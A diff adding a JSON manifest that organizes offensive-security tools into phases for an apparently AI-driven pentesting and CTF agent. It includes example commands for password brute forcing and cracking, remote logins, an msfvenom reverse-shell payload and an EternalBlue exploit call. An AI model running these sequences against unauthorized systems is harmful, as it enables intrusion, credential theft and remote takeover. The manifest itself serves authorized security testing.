@@ -1,0 +1,166 @@
+{
+  "manifest": "hexstrike-pentest-toolset",
+  "version": "1.0",
+  "generated": "2026-12-06",
+  "mcp_server": "hexstrike",
+  "mcp_endpoint": "http://127.0.0.1:8888",
+  "total_tools_detected": 124,
+  "description": "Phase-based tool manifest for AI-driven CTF and pentesting. Group tools by engagement phase so the agent doesn't suffer decision paralysis across 150 MCP functions.",
+  "phases": [
+    {
+      "name": "reconnaissance",
+      "goal": "Map the attack surface: hosts, ports, services, subdomains, technologies",
+      "tools": ["nmap", "masscan", "rustscan", "amass", "subfinder", "httpx", "katana", "gau", "waybackurls", "fierce", "dnsenum", "theharvester", "spiderfoot", "recon-ng", "enum4linux", "enum4linux-ng", "nbtscan", "arp-scan"],
+      "example_sequence": [
+        "nmap -sS -sV -T4 -oA recon/nmap_full <target>",
+        "subfinder -d <domain> -o recon/subdomains.txt",
+        "httpx -l recon/subdomains.txt -title -status-code -o recon/alive.txt",
+        "katana -u <target> -o recon/endpoints.txt"
+      ],
+      "ai_hint": "Start here before any exploitation. Output feeds directly into the scanning phase."
+    },
+    {
+      "name": "web_application",
+      "goal": "Find web vulnerabilities: injection, XSS, misconfigs, exposed panels, tech stack",
+      "tools": ["ffuf", "gobuster", "dirsearch", "arjun", "paramspider", "dalfox", "xsser", "wfuzz", "zaproxy", "nuclei", "wpscan", "feroxbuster", "anew", "qsreplace", "uro", "hakrawler", "jaeles"],
+      "example_sequence": [
+        "ffuf -u http://<target>/FUZZ -w /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt -mc 200,301,302,403 -o web/ffuf.json -of json",
+        "nuclei -t /root/.local/nuclei-templates/http -target http://<target> -severity low,medium,high,critical -json -o web/nuclei.json",
+        "dalfox url http://<target> -o web/xss.txt",
+        "arjun -u http://<target> -oT web/params.txt"
+      ],
+      "ai_hint": "Run nuclei first for quick wins, then ffuf/gobuster for directory discovery, then dalfox for XSS."
+    },
+    {
+      "name": "api_testing",
+      "goal": "Test REST/GraphQL/SOAP APIs: broken auth, injection, schema issues",
+      "tools": ["newman", "inso", "curl", "httpie", "anew", "qsreplace", "uro", "api-schema-analyzer", "graphql-scanner", "jwt-analyzer", "postman", "insomnia"],
+      "example_sequence": [
+        "newman run collection.json -e environment.json --reporters cli,json --reporter-json-export api/newman.json",
+        "inso run collection --cli --env environment -o api/insomnia.json",
+        "jwt-analyzer <token>",
+        "graphql-scanner http://<target>/graphql introspection=true"
+      ],
+      "ai_hint": "Newman and inso are headless CLIs — scriptable, no GUI needed. Use JWT analyzer on any token found."
+    },
+    {
+      "name": "network_ad",
+      "goal": "Active Directory, SMB, WinRM, network pivoting",
+      "tools": ["netexec", "evil-winrm", "smbmap", "enum4linux-ng", "nbtscan", "responder", "medusa", "patator", "hydra", "dotdotpwn", "rpcclient"],
+      "example_sequence": [
+        "netexec smb <target> -u <user> -p <pass> --shares",
+        "evil-winrm -i <target> -u <user> -p <pass>",
+        "smbmap -H <target> -u <user> -p <pass>",
+        "enum4linux-ng <target>"
+      ],
+      "ai_hint": "High-impact phase. Credential reuse from earlier phases often unlocks this."
+    },
+    {
+      "name": "password_attacks",
+      "goal": "Crack hashes, brute force login forms, spray passwords",
+      "tools": ["john", "hashcat", "hashcat-utils", "hydra", "medusa", "patator", "ophcrack", "hash-identifier"],
+      "example_sequence": [
+        "hash-identifier <hash>",
+        "john --wordlist=/usr/share/wordlists/rockyou.txt <hashfile>",
+        "hashcat -m 0 -a 0 <hashfile> /usr/share/wordlists/rockyou.txt",
+        "hydra -L users.txt -P passwords.txt -V <target> http-post-form"
+      ],
+      "ai_hint": "Identify the hash type before cracking. rockyou.txt is in seclists."
+    },
+    {
+      "name": "binary_pwn",
+      "goal": "CTF pwn, reverse engineering, exploit development",
+      "tools": ["pwntools", "pwndbg", "gdb", "ROPgadget", "ropper", "one_gadget", "pwninit", "x8", "ghidra", "radare2", "checksec", "angr", "libc-database", "gdb"],
+      "example_sequence": [
+        "checksec --file=<binary>",
+        "ROPgadget --binary=<binary> | grep system",
+        "one_gadget <libc>",
+        "gdb -q <binary>   # pwndbg auto-loads",
+        "pwninit --bin=<binary> --libc=<libc>"
+      ],
+      "ai_hint": "pwndbg is loaded via ~/.gdbinit. checksec first tells you what mitigations you're fighting."
+    },
+    {
+      "name": "forensics_stego",
+      "goal": "File carving, memory analysis, steganography, firmware",
+      "tools": ["volatility3", "binwalk", "zsteg", "stegsolve", "autopsy", "sleuthkit", "exiftool", "foremost", "bulk-extractor", "scalpel", "testdisk", "photorec", "outguess", "strings", "xxd", "objdump"],
+      "example_sequence": [
+        "binwalk -e <firmware.bin>",
+        "zsteg -a <image.png>",
+        "exiftool <file>",
+        "volatility3 -f <mem.raw> windows.info",
+        "strings <file> | grep -i flag"
+      ],
+      "ai_hint": "stegsolve needs a display; use zsteg first for CLI stego. volatility3 needs a memory dump file."
+    },
+    {
+      "name": "wireless",
+      "goal": "WiFi reconnaissance and testing (needs physical adapter passed into container)",
+      "tools": ["aircrack-ng", "kismet", "wireshark", "tshark", "tcpdump"],
+      "example_sequence": [
+        "tcpdump -i eth0 -w wireless/capture.pcap",
+        "tshark -r wireless/capture.pcap -Y wlan",
+        "aircrack-ng wireless/capture.pcap -w /usr/share/wordlists/rockyou.txt"
+      ],
+      "ai_hint": "Wireless tools install fine but need a USB WiFi adapter passed into the kali-agent container. Without hardware, use tcpdump/tshark on captured pcaps instead."
+    },
+    {
+      "name": "cloud_container",
+      "goal": "Cloud misconfigs, container image scanning, k8s auditing",
+      "tools": ["trivy", "prowler", "scout-suite", "checkov", "kube-hunter", "kube-bench", "terrascan", "docker-bench-security", "clairctl"],
+      "example_sequence": [
+        "trivy image <image:tag>",
+        "kube-hunter --pod",
+        "kube-bench --targets all",
+        "trivy fs <project-dir>",
+        "clairctl analyze <image>"
+      ],
+      "ai_hint": "clairctl analyze needs a Clair server running — use trivy for zero-infra image scanning."
+    },
+    {
+      "name": "osint",
+      "goal": "Passive intelligence: people, domains, leaked credentials, social profiles",
+      "tools": ["sherlock", "social-analyzer", "shodan", "censys", "maltego", "spiderfoot", "theharvester", "recon-ng"],
+      "example_sequence": [
+        "sherlock <username>",
+        "shodan <query>",
+        "censys <query>",
+        "theharvester -d <domain> -b google,bing"
+      ],
+      "ai_hint": "shodan/censys need API keys. sherlock is username-only, no key needed."
+    },
+    {
+      "name": "exploitation",
+      "goal": "Exploit verified vulnerabilities, gain access",
+      "tools": ["metasploit_run", "msfvenom_generate", "searchsploit", "exploit-db", "evil-winrm", "medusa"],
+      "example_sequence": [
+        "searchsploit <service-version>",
+        "msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ip> LPORT=4444 -f exe -o shell.exe",
+        "metasploit_run --module exploit/windows/smb/ms17_010_eternalblue --options '{\"RHOSTS\":\"<target>\"}'",
+        "evil-winrm -i <target> -u <user> -p <pass>"
+      ],
+      "ai_hint": "Only run against authorized targets. Use searchsploit to find exploit names before calling metasploit_run."
+    }
+  ],
+  "aliases_for_hexstrike": {
+    "metasploit": "msfconsole",
+    "exploit-db": "searchsploit",
+    "scout-suite": "ScoutSuite",
+    "shodan-cli": "shodan",
+    "censys-cli": "censys",
+    "volatility": "vol",
+    "volatility3": "vol",
+    "clair": "clairctl",
+    "hashcat-utils": "cap2hccapx, combinator, ...",
+    "sleuthkit": "fls, icat, blkcat, blkls, mmls, fsstat, ..."
+  },
+  "cli_wrappers_built": [
+    "graphql-scanner <endpoint> [k=v...]",
+    "jwt-analyzer <token> [target_url=...]",
+    "api-schema-analyzer <schema-url> [schema_type=openapi]",
+    "have-i-been-pwned <email>   (needs HIBP_API_KEY)",
+    "have-i-been-pwned --password <pw>   (free Pwned Passwords check)"
+  ],
+  "workflow_tip": "Run phases in order: reconnaissance → web_application → network_ad → password_attacks → exploitation. Use binary_pwn and forensics_stego in parallel for CTF. Skip wireless unless you have a passed-through adapter.",
+  "security_note": "HexStrike MCP on :8888 is effectively remote root. Keep it localhost-only; never expose it to the internet."
+}
